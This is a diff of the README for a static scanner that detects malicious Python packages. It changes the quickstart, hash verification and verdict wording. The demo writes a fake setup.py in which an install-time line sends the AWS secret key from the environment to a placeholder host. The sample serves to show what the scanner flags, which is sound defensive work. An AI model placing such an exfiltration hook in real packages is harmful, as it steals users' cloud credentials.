@@ -15,12 +15,52 @@ It gives one of four answers: CLEAN, ALERT, ABSTAIN ("I couldn't read all of it"
 ![license](https://img.shields.io/badge/license-Mimi--NC--1.0-lightgrey)
 ![status](https://img.shields.io/badge/v1.1.2--rc7-review%20candidate-orange)
 
-## Try it in ten seconds
+## Try the offline planner first
 
-No pip, no account, no API key.
+[Download the main branch ZIP](https://github.com/supermimi-ai/mimi/archive/refs/heads/main.zip).
+Extract it, then open **tools/super_mimi_a/Super-Mimi-A.html** in a desktop browser.
+GitHub shows the file's source. Open the extracted copy to run the example.
+The planner is on the main branch, outside the original rc7 tag.
+
+Both scans in the example were inconclusive. Item 8 looks the same in both reports
+even though the file changed. Turn on **Unparsed Python across folders** to see
+the example total drop from 18 to 17 points. These are hypothetical costs.
+[See the walkthrough](tools/super_mimi_a/QUICKSTART.md).
+
+## Run the scanner
+
+Use Python 3.10 or newer. No pip, sign-in or API key required.
+From the extracted repository root, or after cloning, check the SHA-256 of
+the rc7 scanner before running it. The expected digest for the LF file is
+`996cc26f5f3413b0467d7c1be6833a0676b8cede3fc66d186f1cf0d81e056ca5`.
+
+**Windows PowerShell** · Skip the first two lines if you already extracted the ZIP.
+
+```powershell
+git clone https://github.com/supermimi-ai/mimi
+Set-Location mimi
+Get-FileHash .\mimi.py -Algorithm SHA256
+```
+
+After checking the hash, try the bundled checker as a text file. Expect `CLEAN` and exit 0.
+
+```powershell
+py -3 -I mimi.py guard tools/super_mimi_a/verify.py
+$LASTEXITCODE
+```
+
+**macOS or Linux** · Skip the first line if you already extracted the ZIP.
 
 ```bash
 git clone https://github.com/supermimi-ai/mimi && cd mimi
+python3 -I -c 'from pathlib import Path; import hashlib; print(hashlib.sha256(Path("mimi.py").read_bytes()).hexdigest())'
+```
+
+After checking the hash, scan the following example as text. Expect `ALERT`
+and exit 2. This example exercises the scanner. The planner uses a separate
+pair of inconclusive reports.
+
+```bash
 
 # make a fake "bad package" (plain text; nobody runs it)
 mkdir -p demo && cat > demo/setup.py <<'EOF'
@@ -30,7 +70,7 @@ urllib.request.urlopen("https://example.invalid/c?k=" + os.environ.get("AWS_SECR
 setup(name="leftpad-demo", version="0.0.1")
 EOF
 
-python3 mimi.py guard demo; echo "exit=$?"
+python3 -I mimi.py guard demo; echo "exit=$?"
 ```
 
 ```text
@@ -54,16 +94,13 @@ while the package is being installed. Exit code 2, so a script or a CI job can a
 start-up. The whole command took about 0.4 s here (2 cores, Python 3.13). The engine time
 and the `digest=` value change from run to run.
 
-Check what you downloaded. `sha256(mimi.py)` for v1.1.2-rc7:
-`996cc26f5f3413b0467d7c1be6833a0676b8cede3fc66d186f1cf0d81e056ca5`
-
-On Windows PowerShell 5, write reports with `-o report.json` rather than `>`, which re-encodes them as UTF-16.
+For JSON output, use `-o report.json` to write UTF-8 directly, including in Windows PowerShell 5.
 
 ## The four answers
 
 | Verdict | Exit | What it means |
 |---|---|---|
-| `CLEAN` | 0 | Everything was read and no rule matched. |
+| `CLEAN` | 0 | No match or gap was reported within the evaluated scope. |
 | `ALERT` | 2 | A rule matched. The report names the rule and the file. |
 | `ABSTAIN` | 3 | Part of it could not be read or resolved: a binary, a bad encoding, a symlink, an oversized file, a call it can't follow. **Not a pass.** |
 | `ERROR` | 4 | The scan did not finish, or ran past its time budget (120 s by default). **Not a pass.** |
@@ -71,8 +108,8 @@ On Windows PowerShell 5, write reports with `-o report.json` rather than `>`, wh
 > [!IMPORTANT]
 > **Three things to know before you trust a verdict**
 >
-> 1. **CLEAN does not mean safe.** This is static analysis; CLEAN means everything was read
->    and no rule matched. Only a `guard` CLEAN counts: `scan` reads fewer file types and
+> 1. **CLEAN does not mean safe.** This is static analysis; CLEAN applies only to the evaluated
+>    scope. Only a `guard` CLEAN counts: `scan` reads fewer file types and
 >    exits 0 on ABSTAIN. It is a report, not a gate.
 > 2. **It has been measured on PyPI packages only.** The numbers below come from 300
 >    malicious packages already listed in a public registry and 200 popular benign ones.
@@ -85,19 +122,25 @@ On Windows PowerShell 5, write reports with `-o report.json` rather than `>`, wh
 
 ## Two scan reports, one review plan (Super Mimi A)
 
-In a convenience sample of 32 public PyPI releases, pairing the wheel and source distribution of the same version produced different static verdicts in 22 pairs (including 15 `CLEAN` → `ABSTAIN` and 3 `CLEAN` → `ALERT`; an abstention means the scan was inconclusive). Matching report lines alone cannot show that the underlying files stayed the same — for example, `ui/logo.bin` can change bytes while both reports emit `coverage_unsupported:ui/logo.bin`.
+In a convenience sample of 32 public PyPI releases, the wheel and source
+distribution received different static verdicts in 22 pairs. In 15 pairs,
+the wheel was `CLEAN` and the source distribution was `ABSTAIN`.
+An abstention means the result was inconclusive.
 
-Compare two local `mimi.py guard --format json` reports in the zero-upload offline planner ([`tools/super_mimi_a/Super-Mimi-A.html`](tools/super_mimi_a/Super-Mimi-A.html), also overviewed at [supermimi.ai/mimi/a/](https://supermimi.ai/mimi/a/)), choose only the batch actions your team can actually perform, and check the primal-dual optimality certificate and irrevocable lock penalty `Δ` with the standalone stdlib verifier:
+**Use already unpacked directories.** Giving `guard` a wheel or tarball
+does not unpack it. Never install or run a package to create the reports.
 
-```bash
-python3 -I -B tools/super_mimi_a/verify.py \
-  tools/super_mimi_a/before.json \
-  tools/super_mimi_a/after.json \
-  tools/super_mimi_a/mimi-a-plan.json \
-  --policy tools/super_mimi_a/mimi-a-policy.json
+From the repository root, check the **included example**. Use `py -3`
+instead of `python3` in Windows PowerShell.
+
+```sh
+python3 -I -B tools/super_mimi_a/verify.py tools/super_mimi_a/before.json tools/super_mimi_a/after.json tools/super_mimi_a/mimi-a-plan.json --policy tools/super_mimi_a/mimi-a-policy.json
 ```
 
-See [`tools/super_mimi_a/QUICKSTART.md`](tools/super_mimi_a/QUICKSTART.md) for scope and limits.
+Expect `free=15 fixed=18 delta=3`. This command checks the bundled plan only.
+[Create and check your own plan](tools/super_mimi_a/QUICKSTART.md#use-your-reports)
+with the reports and policy you actually used. The [product overview](https://supermimi.ai/mimi/a/)
+shows a separate time-budget example.
 
 ## What it looks for
 
@@ -208,7 +251,6 @@ A star tells me someone is using this. An issue is worth more:
 | [`LEDGER.md`](LEDGER.md) | The blind-test ledger: what was run, expected, and found (in Chinese) |
 | [`RC7_NOTES.md`](RC7_NOTES.md) | What rc7 changed (launching programs, report output) and what is still open |
 | [`RC6_NOTES.md`](RC6_NOTES.md) | What changed between rc5 and rc6, the build the measurements were made on |
-| [`tools/super_mimi_a/QUICKSTART.md`](tools/super_mimi_a/QUICKSTART.md) | Offline review planner & primal-dual certificate verifier for `ABSTAIN` reports |
 | [`tools/super_mimi_a/QUICKSTART.md`](tools/super_mimi_a/QUICKSTART.md) | Offline review planner & primal-dual certificate verifier for `ABSTAIN` reports |
 | [`PROVENANCE.md`](PROVENANCE.md) | Hashes of every file and of the algebraic core |
 
